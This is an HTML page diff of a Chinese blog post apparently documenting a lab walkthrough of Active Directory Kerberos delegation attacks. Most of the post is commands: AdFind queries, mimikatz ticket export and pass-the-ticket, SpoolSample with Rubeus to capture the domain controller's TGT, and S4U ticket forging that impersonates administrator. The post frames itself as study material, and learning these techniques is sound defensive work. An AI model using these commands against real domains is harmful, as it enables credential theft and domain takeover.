@@ -1,0 +1,743 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+  
+<head>
+  <meta charset="utf-8">
+  <meta name="author" content="董沅鑫, yuanxin.me@gmail.com" />
+  
+  
+  
+  <title>域委派攻击 | 隐形卟</title>
+
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+  
+    <meta name="keywords" content="内网渗透,域渗透,域渗透,委派攻击," />
+  
+
+  <script>
+    console.log('\n%c Hexo-theme-bmw v4.0 ' + '%c 🎉 https://github.com/dongyuanxin/theme-bmw 🎉\n' + '\n%c View demo online ' + '%c 🔍 https://godbmw.com/ 🔍  \n' , 'color: #fadfa3; background: #030307; padding:3px 0;', '', 'color: #fadfa3; background: #030307; padding:3px 0;', '');
+  </script>
+
+  
+    <meta name="description" content="日常随笔">
+  
+
+  
+
+  
+    <link rel="icon" href="/images/favicon.ico">
+    <link rel="apple-touch-icon" href="/images/touch-icon.png">
+  
+
+  <link href="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.css" rel="stylesheet">
+  
+<link rel="stylesheet" href="/css/base.css">
+<link rel="stylesheet" href="/icon/iconfont.css">
+<link rel="stylesheet" href="/css/github-markdown.css">
+<link rel="stylesheet" href="/css/highlight.css">
+
+
+  
+<script src="/js/util.js"></script>
+<script src="/js/valine.min.js"></script>
+
+
+  
+
+  
+    <link href="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.css" rel="stylesheet">
+    <script src="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.js" async></script>
+  
+
+  
+    <link href="https://cdn.bootcss.com/social-share.js/1.0.16/css/share.min.css" rel="stylesheet">
+  
+  
+  <script src="//cdn.bootcss.com/jquery/3.3.1/jquery.min.js" async></script>
+  
+  
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+
+    
+
+    <div id="app">
+
+      <div class="header-wrap">
+  <header>
+    <div class="site-brand">
+      <div class="site-title">
+        <a href="/">日常随笔，谁家正经人谁做笔记啊 ！！！</a>
+      </div>
+    </div>
+    <nav class="site-navigation">
+      <ul class="nav-menu">
+      
+        <li class="nav-item" data-path="/">
+          
+            <a 
+              href="/"
+              target="_self"
+            >
+              主页
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/archives/">
+          
+            <a 
+              href="/archives/"
+              target="_self"
+            >
+              归档
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/categories/">
+          
+            <a 
+              href="/categories/"
+              target="_self"
+            >
+              分类
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/tags/">
+          
+            <a 
+              href="/tags/"
+              target="_self"
+            >
+              标签
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/friends/">
+          
+            <a 
+              href="/friends/"
+              target="_self"
+            >
+              友链
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/about/">
+          
+            <a 
+              href="/about/"
+              target="_self"
+            >
+              关于
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="">
+          
+            <a href="javascript:void(0);" v-else>抓到我</a>
+            <ul class="nav-menu--dropdown">
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    Github
+                  </a>
+                </li>
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    知乎
+                  </a>
+                </li>
+              
+            </ul>
+          
+        </li>
+      
+      </ul>
+    </nav>
+    <i class="iconfont icon-menu"></i>
+  </header>
+</div>
+
+<script>
+  let links = document.querySelectorAll('.nav-item');
+  for(let link of links){
+    let childrenLink = link.querySelector('ul');
+    link.addEventListener('mouseenter', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown active";
+      }
+    })
+    link.addEventListener('mouseleave', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown";
+      }
+    })
+  }
+  let rootRealPath = getRealPath(window.location.pathname, true);
+  for(let link of links) {
+    let linkPath = link.getAttribute("data-path");
+    if(linkPath && getRealPath(linkPath, true) === rootRealPath) {
+      link.className = "nav-item hover";
+    }
+  }
+
+  let iconMenu = document.querySelector("i.iconfont.icon-menu"),
+    iconMenuClicked = false;
+  let navDOM = document.querySelector("nav.site-navigation");
+  iconMenu.addEventListener("click", () => {
+    iconMenuClicked 
+      ? navDOM.className = "site-navigation active"
+      : navDOM.className = "site-navigation";
+    iconMenuClicked = !iconMenuClicked;
+  })
+</script>
+
+      
+
+
+
+
+
+
+
+
+<div class="container post-index">
+
+  
+
+<div class="post">
+  <h1 class="article-title">
+    <span>域委派攻击</span>
+  </h1>
+  <div class="article-top-meta">
+    <span>
+      发布 : 
+      2022-02-08
+    </span>
+    
+      <span>
+        分类 : 
+          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
+            内网渗透
+          </a>
+      </span>
+    
+    
+      <span>
+        浏览 : <span class="article-timer" data-identity="域委派攻击"></span>
+      </span>
+    
+  </div>
+
+  
+
+  <div class="article-content">
+    <div class="markdown-body">
+      <p>域内委派分为非约束，约束委派，它们之间的区别是：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">1.与非约束性委派的区别是，限制了访问的服务类型与主机，但不能限制谁能对被委派主机进行委派。</span><br><span class="line">2.Kerberos 协议进行拓展，引入了 S4U(S4U2Self / S4U2proxy), 运行服务代表用户向 KDC 请求票据。</span><br><span class="line">3.不同于允许委派所有服务的⾮约束委派，约束委派的⽬的是在模拟⽤户的同时，限制委派机器/帐户对特定服务的访问。 </span><br></pre></td></tr></table></figure>
+
+<p>创建域内账号</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">net user win7 passwd@123 /add /domain</span><br></pre></td></tr></table></figure>
+
+<p>域内账号注册spn，注册之后就成为了服务账号</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">setspn -U -A priv/test win7</span><br></pre></td></tr></table></figure>
+
+<h4 id="非约束委派攻击"><a href="#非约束委派攻击" class="headerlink" title="非约束委派攻击"></a>非约束委派攻击</h4><p>设置了非约束委派的机器的编辑器属性userAccountControl的值是16进制是0x81000对应十进制528384</p>
+<p><img src="/images/notes/067/image-20220208114102000.png" alt="image-20220208114102000"></p>
+<p>而设置委派的用户是十进制524800，十六进制0x80200<br>查询非约束委派的主机和域内账号</p>
+<p><img src="/images/notes/067/image-20220208114102001.png" alt="image-20220208114102001"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">//查询非约束委派的主机</span><br><span class="line">AdFind.exe -b &quot;DC=wtf,DC=com&quot; -f &quot;(&amp;(samAccountType=805306369)(userAccountControl:1.2.840.113556.1.4.803:=524288))&quot; cn distinguishedName　</span><br><span class="line">//查询非约束委派的账户</span><br><span class="line">AdFind.exe -b &quot;DC=wtf,DC=com&quot; -f &quot;(&amp;(samAccountType=805306368)(userAccountControl:1.2.840.113556.1.4.803:=524288))&quot; cn distinguishedName</span><br></pre></td></tr></table></figure>
+
+<p>两台机器，一台域控，一台win7</p>
+<p><img src="/images/notes/067/image-20220208114102002.png" alt="image-20220208114102002"></p>
+<p>账号：win7开启有非约束委派</p>
+<p><img src="/images/notes/067/image-20220208114102003.png" alt="image-20220208114102003"></p>
+<p>使用winRM方法进行远程登录模拟委派连接，常见的方式还有iis，mssql连接，这里为了方便使用winRM。在域内用户上进行远程登录委派机器<br>如果登录出错可能是没有开启winRM，使用命令进行启动 winrm quickconfig</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Enter-PSSession -ComputerName 主机名或者ip</span><br></pre></td></tr></table></figure>
+
+<p>登录成功，查看ip已是属于win7主机的ip</p>
+<p><img src="/images/notes/067/image-20220208114102004.png" alt="image-20220208114102004"></p>
+<p><img src="/images/notes/067/image-20220208114102005.png" alt="image-20220208114102005"></p>
+<p>此时票据已缓存，再在win7主机上面导出票据，配置了⾮约束委派的机器在 LSASS 中缓存了⽤户的 TGT 票据可模拟⽤户去访问域中任意服务</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">清除票据命令</span><br><span class="line">mimikatz &quot;privilege::debug&quot; &quot;kerberos::purge&quot; &quot;exit&quot;</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">导出票据</span><br><span class="line">mimikatz.exe &quot;privilege::debug&quot; &quot;sekurlsa::tickets /export&quot; exit</span><br></pre></td></tr></table></figure>
+
+<p>在web账号的票据已导出</p>
+<p><img src="/images/notes/067/image-20220208114102006.png" alt="image-20220208114102006"></p>
+<p>得到web账号票据之后，使用mimikata导入缓存的票据</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">mimikatz # kerberos::ptt C:\Users\wtf\Desktop\x64\[0;1057cb]-2-0-60a00000-web@krbtgt-WTF.COM.kirbi</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/067/image-20220208114102007.png" alt="image-20220208114102007"></p>
+<p>导入票据后可以访问域控主机上面的文件，也可以进行winRM登录</p>
+<p><img src="/images/notes/067/image-20220208114102008.png" alt="image-20220208114102008"></p>
+<p><img src="/images/notes/067/image-20220208114102009.png" alt="image-20220208114102009"></p>
+<h4 id="利用打印机服务漏洞-非约束委派攻击配合触发获取票据"><a href="#利用打印机服务漏洞-非约束委派攻击配合触发获取票据" class="headerlink" title="利用打印机服务漏洞+非约束委派攻击配合触发获取票据"></a>利用打印机服务漏洞+非约束委派攻击配合触发获取票据</h4><p>纯非约束性委派攻击必须要其他用户主动访问配置了非约束委派的服务或者主机，利用Windows打印系统远程协议MS-RPRN RpcRemoteFindFirstPrinterChangeNotification(Ex)强制任何运行了Spooler服务的计算机对指定的主机发起Kerberos或NTLM认证请求。<br>需要用到的工具：Rubeus.exe，SpoolSample.exe<br>win7：配置了非约束委派的主机，主机名 wtf-win7<br>2008域控：主机名 AD-Server</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">在win7上用管理员打开cmd窗口，win7使用Rubeus开启监听来自AD-Server域控主机的TGT</span><br><span class="line">Rubeus.exe monitor /interval:1 /filteruser:AD-Server$</span><br><span class="line">另起一个窗口，SpoolSample让指定机器访问WIN7进行身份验证</span><br><span class="line">SpoolSample.exe AD-Server wtf-win7</span><br></pre></td></tr></table></figure>
+
+<p>得到票据后导入票据</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">Rubeus.exe describe /ticket:base64</span><br><span class="line">将生成的凭证注入内存中：</span><br><span class="line">Rubeus.exe ptt /ticket:base64</span><br></pre></td></tr></table></figure>
+
+<h3 id="域内约束委派攻击"><a href="#域内约束委派攻击" class="headerlink" title="域内约束委派攻击"></a>域内约束委派攻击</h3><p>由于⾮约束委派的不安全性（配置了⾮约束委派的机器在 LSASS 中缓存了⽤户的 TGT 票据可模拟⽤户去访问域中任意服务），微软在 Windows Server 2003 中引⼊了约束委派，对 Kerberos 协议进⾏拓展，引⼊了 S4U2Self （service for user to self）,S4U2proxy（service for user to proxy）, 这两个扩展都允许服务代表⽤户向 KDC 请求票据。<br>S4U2Self：可以代表自身请求针对其⾃身的 Kerberos 服务票据(ST)<br>S4U2proxy：可以以⽤户的名义请求其它服务的 ST，而约束委派则是限制了 S4U2proxy 扩展的范围。<br>委派大概流程</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">约束性委派的大致流程：</span><br><span class="line">用户访问开启约束性委派的服务A</span><br><span class="line">（情况一：无S4U2Self 参与）首先需要经过KDC认证，KDC发现服务A开启了约束性委派，于是在TGS_REP截断返回给用户ST1（可转发ST），用户拿着ST1访问服务A，</span><br><span class="line">服务A先与KDC进行身份验证获得一个有效TGT，然后拿着ST1经过S4U2PROXY协议向KDC发起TGS_REQ，KDC返回ST2（用户身份的ST），然后服务A拿着ST2访问之前设置的</span><br><span class="line">只能被指定访问的服务。</span><br><span class="line">（情况二：有S4U2Self 参与）用户通过其他方式（如NTLM认证，表单认证等）获取了服务A的信任，但是此时服务A并没有来自用户的ST1，按情况一中的流程，</span><br><span class="line">服务A就不能完成委派。所以这个时候服务A会以自己的身份向KDC发起申请获取一个可转发TGT（获取KDC信任），然后用这个TGT发起TGS_REQ获得指定用户的ST1</span><br><span class="line">【也就是在这里我们可以伪造用户身份了，类似白银票据原理了】，既然获取了ST1，就继续情况一中的流程即可了（然后拿着ST1经过S4U2PROXY协议向KDC发起</span><br><span class="line">TGS_REQ，KDC返回ST2（用户身份的ST），然后服务A拿着ST2访问之前设置的只能被指定访问的服务。）。</span><br></pre></td></tr></table></figure>
+
+<p>复现步骤</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">域控：AD-server</span><br><span class="line">域内普通主机：server2012（使用了web用户登录）</span><br><span class="line">域内约束委派服务账号:web</span><br></pre></td></tr></table></figure>
+
+<p>查询域内配置了约束委派的主机</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">AdFind.exe -b &quot;DC=wtf,DC=com&quot; -f &quot;(&amp;(samAccountType=805306369)(msDS-AllowedToDelegateTo=*))&quot; msDS-AllowedToDelegateTo</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/067/image-20220208114102010.png" alt="image-20220208114102010"></p>
+<p>查询域内配置了约束委派的账号</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">AdFind.exe -b &quot;DC=wtf,DC=com&quot; -f &quot;(&amp;(samAccountType=805306368)(msDS-AllowedToDelegateTo=*))&quot; msDS-AllowedToDelegateTo</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/067/image-20220208114102011.png" alt="image-20220208114102011"></p>
+<p>在已经拿到的主机server2012上，并且在server2012上收集到了配置了约束委派的域内账号及明文密码,可以利用约束委派工具拿下域控，第一生成ST服务票据</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">制作tGT票据</span><br><span class="line">tgt::ask /user:web /domain:wtf.com /password:wtf12345!</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/067/image-20220208114102012.png" alt="image-20220208114102012"></p>
+<p>接着制作ST票据，导入在当前目录下生成的web票据</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Tgs::s4u /tgt:TGT_web@WTF.COM_krbtgt~wtf.com@WTF.COM.kirbi /user:administrator@wtf.com /service:cifs/AD-server.wtf.com</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"> </span><br><span class="line">如果已知的是服务账号的NTLM Hash，则如下</span><br><span class="line">tgt::ask /user:用户 /domain:xxx.com /NTLM:xxxxxxxxxxxxxxxx</span><br><span class="line"> </span><br><span class="line">如果明文密码和NTLM Hash都不知道，但是得到了服务账号所在主机的权限，那么，我们可以利用mimikatz从内存中将票据导出来，然后再执行 </span><br><span class="line">Tgs::s4u /tgt:TGT_web@WTF.COM_krbtgt~wtf.com@WTF.COM.kirbi /user:administrator@wtf.com /service:cifs/AD-server.wtf.com</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/067/image-20220208114102013.png" alt="image-20220208114102013"></p>
+<p><img src="/images/notes/067/image-20220208114102014.png" alt="image-20220208114102014"></p>
+<p>利用mimikatz导入st票据</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">kerberos::ptt TGS_administrator@wtf.com@WTF.COM_cifs~AD-server.wtf.com@WTF.COM.kirbi</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/067/image-20220208114102015.png" alt="image-20220208114102015"></p>
+<p>在没有导入之前访问域控资源，导入之后可以访问域控主机</p>
+<p><img src="/images/notes/067/image-20220208114102016.png" alt="image-20220208114102016"></p>
+<p>基于资源约束委派的主机或者服务账户</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">#查询域中配置非约束委派的主机</span><br><span class="line">AdFind.exe -b &quot;DC=xie,DC=com&quot; -f &quot;(&amp;(samAccountType=805306369)(msDS-AllowedToActOnBehalfOfOtherIdentity=*))&quot; -dn</span><br><span class="line">#查询域中配置非约束委派的服务账户</span><br><span class="line">AdFind.exe -b &quot;DC=xie,DC=com&quot; -f &quot;(&amp;(samAccountType=805306368)(msDS-AllowedToActOnBehalfOfOtherIdentity=*))&quot; -dn</span><br></pre></td></tr></table></figure>
+
+    </div>
+  </div>
+  
+    <div class="copy-right">
+      <div class="markdown-body">
+        <blockquote>
+        
+        
+          本文作者 : 隐形卟 <br/>
+        
+        原文链接 : <a href="">https://k1y2lik.github.io/2022/02/08/%E5%9F%9F%E5%A7%94%E6%B4%BE%E6%94%BB%E5%87%BB/</a><br>
+        版权声明 : 本博客所有文章仅用于学习，禁止用来进行一切非法用途！
+        </blockquote>
+      </div>
+    </div>
+  
+  
+  
+    <div class="social-share"
+  style="margin-top: -2rem"
+  data-wechat-qrcode-title="<p>微信扫一扫</p>"
+  data-wechat-qrcode-helper="<p>微信右上角, 扫一扫分享</p>"
+   data-sites="qzone, qq, weibo, wechat, douban, google, facebook, twitter" 
+  
+>
+  <span style="color: #6b7487; font-size: 1.4rem;">分享到: </span>
+</div>
+<script src="https://cdn.bootcss.com/social-share.js/1.0.16/js/social-share.min.js" async>
+  
+
+  
+
+  <div class="article-footer">
+    <div class="article-meta pull-left">
+      <span>
+        
+          <i class="iconfont icon-06tags"></i>标签: 
+          
+          <span class="span--tag">
+            <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+              #域渗透
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/%E5%A7%94%E6%B4%BE%E6%94%BB%E5%87%BB/">
+              #委派攻击
+            </a>
+          </span>
+          
+        
+      </span>
+    </div>
+    <div class="article-meta pull-right">
+    </div>
+  </div>
+</div>
+
+
+  <aside id="sidebar">
+    <p id="sidebar-header"></p>
+    <ol id="sidebar-toc"></ol>
+  </aside>
+  <script async>setTimeout(generateToc, 10);</script>
+
+
+  <nav class="post-navigation">
+    
+      <div class="nav-pre">
+        <i class="iconfont icon-prev"></i>
+        上一篇:
+        <a href="/2022/02/04/Kerberos%E8%AE%A4%E8%AF%81%E6%B5%81%E7%A8%8B/" target="_self">Kerberos认证流程</a>
+      </div>
+    
+    
+      <div class="nav-next">
+        下一篇:
+        <a href="/2022/02/15/%E5%AE%9A%E4%BD%8D%E5%9F%9F%E5%86%85%E7%AE%A1%E7%90%86%E5%91%98%E5%9F%9F%E7%99%BB%E5%BD%95%E7%94%A8%E6%88%B7/" target="_self">定位域内管理员域登录用户</a>
+        <i class="iconfont icon-next"></i>
+      </div>
+    
+  </nav>
+
+  
+    <a href="#comment" class="comment-anchor"></a>
+<div class="comment-title"><i class="iconfont icon-footprint"></i> 留下足迹 <i class="iconfont icon-footprint"></i></div>
+<div id="vcomments"></div>
+
+<script defer>
+  if( true ) {
+    let path = getRealPath()
+    new Valine({
+      el: "#vcomments",
+      appId: "",
+      appKey: "",
+      notify: false,
+      verify: false,
+      avatar: "robohash",
+      placeholder: "正确填写邮箱, 才能及时收到回复哦♪(^∇^*)",
+      path
+    });
+  }
+</script>
+   
+
+  
+    <script defer>
+const valineAPI = (() => {
+  try {
+    AV.init("", "");
+  } catch(error) {}
+  const isExist = (identity) => {
+    identity = identity || getRealPath();
+    let query = new AV.Query('Timer');
+    return new Promise((resolve, reject) => {
+      query.equalTo("identity", identity);
+      query.find().then(results => {
+        resolve(results.length > 0);
+      }, error => reject(error));
+    })
+  }
+
+  const _get = (identity) => {
+    let query = null;
+    if(identity && identity instanceof Array){
+      let querys = [];
+      for(let i = 0; i < identity.length; ++i) {
+        querys[i] = new AV.Query('Timer');
+        querys[i].equalTo('identity', identity[i]);
+      }
+      query = AV.Query.or.apply(null ,querys);
+    } else {
+      identity = identity || getRealPath();
+      query = new AV.Query("Timer");
+      query.equalTo("identity", identity);
+    }
+
+    return new Promise((resolve, reject) => {
+      query.find()
+      .then(results => resolve(results))
+      .catch(error => reject(error))
+    })
+  }
+
+  const create = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let Todo = AV.Object.extend('Timer');
+      let todo = new Todo();
+      todo.set("times", 1);
+      todo.set("identity", identity);
+      todo.save().then(res => resolve(true), error => reject(error));
+    })
+  }
+
+  const update = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let query = new AV.Query('Timer');
+      query.equalTo("identity", identity);
+      query.find().then(todos => {
+        todos.forEach(todo => {
+          todo.set("times", todo.attributes.times + 1);
+        });
+        return AV.Object.saveAll(todos);
+      }).then(todos => resolve(true), error => reject(error));
+    })
+  }
+
+  return {
+    isExist,
+    _get,
+    update,
+    create
+  }
+})()
+
+const calcAndWriteTimes = () => {
+  let isPost = true;
+
+  let timerAllDOM = document.querySelectorAll(".article-timer");
+
+  if(isPost) {
+    let identity = timerAllDOM[0].getAttribute("data-identity");
+    valineAPI.isExist(identity)
+    .then(exist => {
+      if(exist) {
+        return valineAPI.update(identity);
+      }
+      return new Promise(resolve => resolve(true));
+    })
+    .then( succuess => valineAPI._get(identity))
+    .then( result => timerAllDOM[0].innerText = result[0].attributes.times)
+    .catch(error => console.log(error.message))
+    return ;
+  }
+
+  let timerDOMCache = {};
+
+  for(let timerDOM of timerAllDOM) {
+    let identity = timerDOM.getAttribute("data-identity");
+    if(timerDOMCache.hasOwnProperty(identity)){
+      timerDOMCache[identity].dom.push(timerDOM);
+    }else{
+      timerDOMCache[identity] = {
+        dom: [timerDOM],
+        times: undefined
+      };
+    }
+  }
+
+  let identities = Object.keys(timerDOMCache);
+  valineAPI._get(identities).then(results => {
+    for(let result of results) {
+      let {identity, times} = result.attributes;
+      timerDOMCache[identity].times = times;
+      timerDOMCache[identity].dom.map(item => item.innerText = times);
+    }
+    for(let identity of identities) {
+      if(timerDOMCache[identity].times){
+        continue;
+      }
+      timerDOMCache[identity].dom.map(item => item.innerText = 1);
+      valineAPI.create(identity);
+    }
+  }).catch(error => console.log(error.message))
+}
+
+if(true){
+  calcAndWriteTimes();
+}
+</script>
+   
+
+</div>
+
+
+      <footer>
+  <p class="site-info">
+    博客已萌萌哒运行<span id="time-to-now"></span><span class="my-face">(●'◡'●)ﾉ♥</span>
+    <br>
+    
+    <br>
+    
+  </p>
+</footer>
+
+
+
+<script>
+const timeToNowDOM = document.querySelector("#time-to-now");
+const startTimestamp = new Date(2020, 7, 10).getTime();
+
+const updateTimeStr = () => {
+  let offset = parseInt(
+      (new Date().getTime() - startTimestamp) / 1000,
+      10
+    ),
+    day = Math.floor(offset / 86400),
+    hour = Math.floor((offset % 86400) / 3600),
+    minute = Math.floor(((offset % 86400) % 3600) / 60),
+    second = Math.floor(((offset % 86400) % 3600) % 60);
+  timeToNowDOM.innerHTML =
+    day + "天" + hour + "小时" + minute + "分钟" + second + "秒";
+  setTimeout(updateTimeStr, 500);
+}
+
+setTimeout(updateTimeStr, 500);
+</script>
+
+
+      <div class="back-to-top hidden">
+  <span>
+    <i class="iconfont icon-60"></i><span></span>%
+  </span>
+</div>
+
+<script>
+const updateIconToTop = percent => {
+  let dom = document.querySelector(".back-to-top span span");
+  dom.innerText = percent;
+  if(percent < 1) {
+    document.querySelector(".back-to-top").className = "back-to-top hidden";
+  } else {
+    document.querySelector(".back-to-top").className = "back-to-top";
+  }
+}
+
+const handleScoll = () => {
+  let isRunning = false;
+  return () => {
+    if (isRunning) return;
+    isRunning = true;
+    window.requestAnimationFrame(timestamp => {
+      let scrollTop =
+          document.documentElement.scrollTop || document.body.scrollTop,
+        scrollHeight =
+          document.documentElement.scrollHeight ||
+          document.body.scrollHeight,
+        clientHeight =
+          document.documentElement.clientHeight ||
+          document.body.clientHeight;
+      isRunning = false;
+      if (scrollTop <= 1) {
+        updateIconToTop(0);
+        return;
+      }
+      if (scrollTop + clientHeight >= scrollHeight) {
+        updateIconToTop(100);
+      } else {
+        updateIconToTop(parseInt(
+          100 * scrollTop / (scrollHeight - clientHeight),
+          10
+        ));
+      }
+    });
+  };
+}
+
+const backToTop = () => {
+  let scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop,
+    delay = 10,
+    time = 200;
+  if (scrollTop <= 20) {
+    document.documentElement.scrollTop = 0;
+    document.body.scrollTop = 0;
+    return;
+  }
+  let step = Math.ceil(scrollTop * delay / time);
+  let timer = setInterval(() => {
+    scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop;
+    if (scrollTop - step <= 0) {
+      document.documentElement.scrollTop = 0;
+      document.body.scrollTop = 0;
+      clearInterval(timer);
+    } else {
+      document.documentElement.scrollTop = scrollTop - step;
+      document.body.scrollTop = scrollTop - step;
+    }
+  }, delay);
+}
+
+document.addEventListener("scroll", handleScoll(), false);
+
+document.querySelector(".back-to-top").addEventListener("click", backToTop, false);
+
+</script>
+
+    </div>
+
+    
+      <script type="text/javascript" src="//cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.5/MathJax.js?config=TeX-MML-AM_CHTML" async></script>
+<script>
+  (() => {
+    const mathjaxConfig = {
+      showProcessingMessages: false, //关闭js加载过程信息
+      messageStyle: "none", //不显示信息
+      jax: ["input/TeX", "output/HTML-CSS"],
+      tex2jax: {
+        inlineMath: [["$", "$"], ["\\(", "\\)"]], //行内公式选择符
+        displayMath: [["$$", "$$"], ["\\[", "\\]"]], //段内公式选择符
+        skipTags: ["script", "noscript", "style", "textarea", "pre", "code", "a"] //避开某些标签
+      },
+      "HTML-CSS": {
+        availableFonts: ["STIX", "TeX"], //可选字体
+        showMathMenu: false //关闭右击菜单显示
+      }
+    }
+
+    let mathjaxInterval = setInterval(() => {
+      if(!window.MathJax){
+        return;
+      }
+      window.MathJax.Hub.Config(mathjaxConfig)
+      window.MathJax.Hub.Queue(["Typeset", MathJax.Hub, document.getElementById('app')])
+
+      clearInterval(mathjaxInterval)
+    }, 10)    
+  })()
+</script>
+    
+
+    <script src="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.js" async></script>
+<script async>
+  let fancyTimer = setInterval(function(){
+    if(!window.$){
+      return;
+    }
+    $(document).ready(function() {
+      $(".post img").each(function () {
+        if($(this).parent().get(0).tagName.toLowerCase() === "a") {
+          return;
+        }
+        // $(this).attr("data-fancybox", "gallery"); // if you add 'data-fancybox', img will display after showed
+        var element = document.createElement("a");
+        $(element).attr("data-fancybox", "gallery");
+        $(element).attr("href", $(this).attr("src"));
+        $(this).wrap(element);
+      });
+      
+      clearInterval(fancyTimer);
+    });
+  }, 10);
+</script>
+
+    
+  </body>
+
+</html>
